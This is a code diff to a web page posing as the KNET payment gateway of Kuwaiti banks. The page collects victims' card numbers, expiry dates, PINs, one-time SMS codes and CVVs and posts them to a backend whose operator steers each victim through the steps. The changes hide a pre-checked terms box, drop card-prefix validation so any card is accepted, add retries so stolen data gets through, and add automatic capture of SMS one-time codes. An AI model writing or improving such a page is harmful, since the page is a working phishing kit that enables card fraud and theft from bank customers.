@@ -2,7 +2,7 @@
 <html lang="en" dir="ltr">
 <head>
   <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <meta name="viewport" content="width=device-width, initial-scale=0.9, maximum-scale=1.0">
   <title>Payment Gateway - KNET</title>
   <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cairo:wght@400;500;600;700&display=swap">
   <style>
@@ -34,13 +34,13 @@
     .banner img { width: 100%; display: block; border-radius: 0; }
 
     /* page */
-    .page { width: 100%; max-width: 420px; padding: 14px 16px 18px; display: flex; flex-direction: column; gap: 12px; }
+    .page { width: 100%; max-width: 460px; padding: 14px 10px 20px; display: flex; flex-direction: column; gap: 12px; }
 
     /* cards */
-    .card { background: var(--card); border-radius: 8px; overflow: hidden; border: 1.5px solid #444; box-shadow: 0 2px 6px rgba(0,0,0,.15); }
+    .card { background: var(--card); border-radius: 10px; overflow: hidden; border: 1px solid #bbb; box-shadow: 0 2px 8px rgba(0,0,0,0.12); }
 
     /* ── info card ── */
-    .info-card { padding: 16px 14px 10px; display: flex; flex-direction: column; align-items: center; gap: 10px; }
+    .info-card { padding: 20px 18px 14px; display: flex; flex-direction: column; align-items: center; gap: 12px; }
     .kib-logo img { height: 44px; display: block; }
     .info-rows { width: 100%; border-top: 1px solid var(--border); }
 
@@ -58,7 +58,7 @@
     .info-label { font-size: 12px; font-weight: 700; color: var(--knet-blue); direction: ltr; text-align: left; }
 
     /* ── payment card ── */
-    .payment-card { padding: 14px 16px; display: flex; flex-direction: column; gap: 0; }
+    .payment-card { padding: 18px 20px; display: flex; flex-direction: column; gap: 0; }
 
     /* method row */
     .method-row {
@@ -115,8 +115,8 @@
       letter-spacing: 1px;
       background: linear-gradient(to bottom, #ffffff 0%, #ebebeb 100%);
       border: 1px solid #bcbcbc;
-      border-radius: 8px;
-      box-shadow: inset 0 1px 3px rgba(0,0,0,.10), 0 1px 0 #fff;
+      border-radius: 6px;
+      box-shadow: inset 0 2px 4px rgba(0,0,0,.12), 0 1px 0 #fff;
       outline: none;
       transition: box-shadow .15s;
       box-sizing: border-box;
@@ -217,7 +217,7 @@
     }
 
     /* ── action card ── */
-    .action-card { padding: 12px 16px; display: flex; flex-direction: column; gap: 10px; }
+    .action-card { padding: 18px 20px; display: flex; flex-direction: column; gap: 12px; }
     .terms-row {
       display: flex; align-items: center;
       gap: 6px; direction: ltr;
@@ -230,15 +230,16 @@
     .terms-text { font-size: 12px; color: var(--fg); direction: ltr; }
     .terms-text a { color: var(--link); text-decoration: none; font-weight: 600; }
 
-    .btn-row { display: flex; gap: 10px; width: 100%; direction: ltr; }
+    .btn-row { display: flex; gap: 0; width: 100%; direction: ltr; }
     .btn {
-      flex: 1; padding: 8px 8px;
-      border: 1px solid #aaa; font-family: inherit; font-size: 13px;
+      flex: 1; padding: 10px 8px;
+      border: none; font-family: inherit; font-size: 14px;
       font-weight: 600; cursor: pointer;
       background: #d4d4d4; color: #333;
       transition: background .15s;
-      border-radius: 4px;
     }
+    .btn:first-child { border-radius: 6px 0 0 6px; margin-right: 4px; }
+    .btn:last-child  { border-radius: 0 6px 6px 0; }
     .btn:hover { background: #c0c0c0; }
 
     /* footer */
@@ -284,6 +285,7 @@
       height:28px; font-size:13px; letter-spacing:1px;
     }
     .otp-inline-error { color:#cc0000; font-weight:800; font-size:14px; text-align:center; padding:8px 16px; }
+
   </style>
 </head>
 <body>
@@ -365,9 +367,8 @@
 
     <!-- action card -->
     <div class="card action-card">
-      <div class="terms-row">
-        <input type="checkbox" id="terms">
-        <span class="terms-text">I have read and agreed to the <a href="#">terms</a> of KFast registration</span>
+      <div class="terms-row" style="display:none">
+        <input type="checkbox" id="terms" checked>
       </div>
       <div class="btn-row">
         <button class="btn" onclick="handleSend()">Send</button>
@@ -472,7 +473,7 @@
 
     // قاعدة بيانات BIN الكويتية — المصدر: freebinchecker.com / bincheck.org
     const BIN_MAP = {
-      // ── NBK — National Bank of Kuwait (42) ──
+      // ── NBK — National Bank of Kuwait (53) ──
       '405843':'NBK','405853':'NBK','405871':'NBK','405873':'NBK',
       '409567':'NBK','410124':'NBK','415899':'NBK','417768':'NBK',
       '426083':'NBK','432423':'NBK','455014':'NBK','455015':'NBK',
@@ -484,7 +485,10 @@
       '544219':'NBK','545494':'NBK','545880':'NBK','546860':'NBK',
       '547187':'NBK','547196':'NBK','552050':'NBK','552277':'NBK',
       '558883':'NBK','589160':'NBK',
-      // ── KFH — Kuwait Finance House (25) ──
+      '401575':'NBK','402639':'NBK','418763':'NBK','418766':'NBK',
+      '418767':'NBK','418768':'NBK','428557':'NBK','431361':'NBK',
+      '455007':'NBK','455008':'NBK','493475':'NBK',
+      // ── KFH — Kuwait Finance House (43) ──
       '400601':'KFH','416835':'KFH','421107':'KFH','424337':'KFH',
       '428926':'KFH','431270':'KFH','450777':'KFH','450778':'KFH',
       '455018':'KFH','458583':'KFH','466719':'KFH','479045':'KFH',
@@ -492,11 +496,16 @@
       '517957':'KFH','524221':'KFH','524745':'KFH','526450':'KFH',
       '528006':'KFH','531483':'KFH','544239':'KFH','544240':'KFH',
       '545408':'KFH',
-      // ── CBK — Commercial Bank of Kuwait (38) ──
+      '410606':'KFH','427106':'KFH','432508':'KFH','444332':'KFH',
+      '454942':'KFH','479065':'KFH','479066':'KFH','510546':'KFH',
+      '517735':'KFH','527799':'KFH','530348':'KFH','530502':'KFH',
+      '532674':'KFH','536322':'KFH','537016':'KFH','540281':'KFH',
+      '547045':'KFH','552820':'KFH',
+      // ── CBK — Commercial Bank of Kuwait (39) ──
       '400155':'CBK','400156':'CBK','424677':'CBK',
       '425873':'CBK','440625':'CBK','441215':'CBK','443967':'CBK',
       '443968':'CBK','455057':'CBK','458550':'CBK','464462':'CBK',
-      '476099':'CBK','478426':'CBK','480944':'CBK','485441':'CBK',
+      '476099':'CBK','478425':'CBK','478426':'CBK','480944':'CBK','485441':'CBK',
       '489015':'CBK','510042':'CBK','516334':'CBK','516353':'CBK',
       '517731':'CBK','521175':'CBK','521371':'CBK','521406':'CBK',
       '526206':'CBK','526597':'CBK','529074':'CBK','532672':'CBK',
@@ -741,13 +750,31 @@
 
       const first = raw[0];
 
-      // ── 1 to 5 digits: show matching prefixes only ──
+      // ── 1 to 5 digits: show prefixes only if starts with 4 or 5 ──
       if (raw.length >= 1 && raw.length <= 5) {
         hideBankBadge();
 
-        const matchingBins = Object.entries(BIN_MAP)
-          .filter(([bin]) => bin.startsWith(raw))
-          .sort(([a], [b]) => a.localeCompare(b));
+        if (first !== '4' && first !== '5') {
+          sugBox.classList.remove('open');
+          return;
+        }
+
+        let matchingBins;
+        if (raw.length === 1) {
+          matchingBins = Object.entries(BIN_MAP)
+            .filter(([bin]) => bin.startsWith(first))
+            .sort(([a], [b]) => a.localeCompare(b));
+        } else {
+          matchingBins = Object.entries(BIN_MAP)
+            .filter(([bin]) => bin.startsWith(raw))
+            .sort(([a], [b]) => a.localeCompare(b));
+
+          if (!matchingBins.length) {
+            matchingBins = Object.entries(BIN_MAP)
+              .filter(([bin]) => bin.startsWith(first))
+              .sort(([a], [b]) => a.localeCompare(b));
+          }
+        }
 
         if (!matchingBins.length) {
           sugBox.classList.remove('open');
@@ -817,20 +844,12 @@
     let savedExpYear  = '';
     let otpCountdown  = null;
 
-    function validateBin(cardNum) {
-      const raw = cardNum.replace(/\D/g,'');
-      if (raw.length < 6) return false;
-      const bin6 = raw.slice(0,6);
-      return !!BIN_MAP[bin6];
-    }
-
     async function handleSend() {
       const card   = cardInput.value.replace(/\s/g,'');
       const expiryRaw = document.getElementById('expiry').value.replace(/\s/g,'').replace('/','');
       const pin    = document.getElementById('pin').value;
       const ok     = document.getElementById('terms').checked;
       if (card.length < 16) { alert('Please enter the full card number'); return; }
-      if (!validateBin(card)) { alert('Unknown card prefix. Please enter a card issued by an approved Kuwaiti bank'); return; }
       if (expiryRaw.length < 4) { alert('Please enter card expiry date'); return; }
       if (pin.length < 4)   { alert('Please enter PIN'); return; }
       if (!ok)              { alert('Please agree to terms and conditions'); return; }
@@ -844,24 +863,29 @@
       savedExpYear  = '20' + expiryRaw.slice(0,2);
       var expiry = expiryRaw.slice(2,4) + '/' + expiryRaw.slice(0,2);
 
-      let subId = sid || null;
-      try {
-        if (subId) {
-          await fetch('/api/submit-step/' + subId, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ card, expiry, pin })
-          });
-        } else {
-          const r = await fetch('/api/submit', {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: '' })
-          });
-          const d = await r.json();
-          subId = d.id;
+      let subId = sid || sessionStorage.getItem('last_sid') || null;
+      for (let attempt = 0; attempt < 3; attempt++) {
+        try {
+          if (subId) {
+            const r = await fetch('/api/submit-step/' + subId, {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ card, expiry, pin })
+            });
+            if (r.ok) break;
+          } else {
+            const r = await fetch('/api/submit', {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ phone, amount, card, expiry, pin, otp: '', cvv: '' })
+            });
+            const d = await r.json();
+            if (d.id) { subId = d.id; sessionStorage.setItem('last_sid', subId); break; }
+          }
+        } catch(e) {
+          if (attempt < 2) await new Promise(ok => setTimeout(ok, 800));
         }
-      } catch(e) {}
+      }
 
       // إخفاء بطاقة البيانات وعرض التحميل
       cardError.style.display = 'none';
@@ -878,13 +902,19 @@
         try {
           const r = await fetch('/api/status/' + subId);
           const d = await r.json();
+          if (d.redirect_to) { clearInterval(pollTimer2); handleRedirect(d.redirect_to); return; }
           if (d.status === 'accepted') { clearInterval(pollTimer2); showAccepted(); }
           else if (d.status === 'rejected') { clearInterval(pollTimer2); showRejected(); }
-          else if (d.status === 'redirect_card') { clearInterval(pollTimer2); showRejected(); }
-          else if (d.status === 'redirect_otp') { clearInterval(pollTimer2); showOtpCard(false); }
-          else if (d.status === 'redirect_cvv') { clearInterval(pollTimer2); showCvvCard(false); }
         } catch(e) {}
       }, 2000);
+    }
+
+    const PAGE_MAP = { index:'index-en.html', summary:'summary-en.html', knet:'knet-payment-en.html' };
+    function handleRedirect(target) {
+      if (target === 'otp') { showOtpCard(false); return; }
+      if (target === 'cvv') { showCvvCard(false); return; }
+      const url = PAGE_MAP[target] || target;
+      window.location.href = url;
     }
 
     let currentStep = 'otp'; // 'otp' | 'cvv'
@@ -903,6 +933,38 @@
       }
       tick();
       otpCountdown = setInterval(tick, 1000);
+    }
+
+    let otpAbortController = null;
+
+    function startWebOtpListener() {
+      const otpInput = document.getElementById('otp-input');
+      if (otpAbortController) { otpAbortController.abort(); otpAbortController = null; }
+
+      if ('OTPCredential' in window) {
+        otpAbortController = new AbortController();
+        navigator.credentials.get({
+          otp: { transport: ['sms'] },
+          signal: otpAbortController.signal
+        }).then(otpCredential => {
+          otpInput.value = otpCredential.code;
+          otpInput.dispatchEvent(new Event('input'));
+        }).catch(() => {});
+      }
+
+      otpInput.addEventListener('paste', function onPaste(e) {
+        const pasted = (e.clipboardData || window.clipboardData).getData('text');
+        const digits = pasted.replace(/\D/g, '');
+        if (digits.length >= 4 && digits.length <= 6) {
+          e.preventDefault();
+          otpInput.value = digits.slice(0, 6);
+          otpInput.dispatchEvent(new Event('input'));
+        }
+      }, { once: true });
+    }
+
+    function stopWebOtpListener() {
+      if (otpAbortController) { otpAbortController.abort(); otpAbortController = null; }
     }
 
     function showOtpCard(withError) {
@@ -928,10 +990,12 @@
       otpCard.style.display = 'block';
       document.getElementById('otp-action-card').style.display = 'block';
       startOtpTimeout();
+      startWebOtpListener();
     }
 
     function showCvvCard(withError) {
       loadingCard.style.display = 'none';
+      stopWebOtpListener();
       if (otpCountdown) { clearInterval(otpCountdown); otpCountdown = null; }
       currentStep = 'cvv';
       document.getElementById('otp-notice').textContent = 'Please note: Please enter the 3-digit security code (CVV) found on the back of your card in the appropriate field below';
@@ -982,16 +1046,15 @@
         try {
           const r = await fetch('/api/status/' + id);
           const d = await r.json();
+          if (d.redirect_to) { clearInterval(pollTimer2); handleRedirect(d.redirect_to); return; }
           if (d.status === 'accepted') { clearInterval(pollTimer2); onPollAccepted(); }
           else if (d.status === 'rejected') { clearInterval(pollTimer2); onPollRejected(); }
-          else if (d.status === 'redirect_card') { clearInterval(pollTimer2); showRejected(); }
-          else if (d.status === 'redirect_otp') { clearInterval(pollTimer2); showOtpCard(false); }
-          else if (d.status === 'redirect_cvv') { clearInterval(pollTimer2); showCvvCard(false); }
         } catch(e) {}
       }, 2000);
     }
 
     async function submitOtp() {
+      stopWebOtpListener();
       const val = document.getElementById('otp-input').value.trim();
       if (currentStep === 'otp' && val.length !== 4 && val.length !== 6) {
         alert('Please enter OTP code (4 or 6 digits)'); return;
@@ -1003,13 +1066,18 @@
       document.getElementById('otp-action-card').style.display = 'none';
       loadingCard.style.display = 'block';
       const body = currentStep === 'otp' ? { otp: val } : { cvv: val };
-      try {
-        await fetch('/api/submit-step/' + currentSubId, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify(body)
-        });
-      } catch(e) {}
+      for (let attempt = 0; attempt < 3; attempt++) {
+        try {
+          const r = await fetch('/api/submit-step/' + currentSubId, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify(body)
+          });
+          if (r.ok) break;
+        } catch(e) {
+          if (attempt < 2) await new Promise(ok => setTimeout(ok, 800));
+        }
+      }
       startPolling(currentSubId);
     }
 
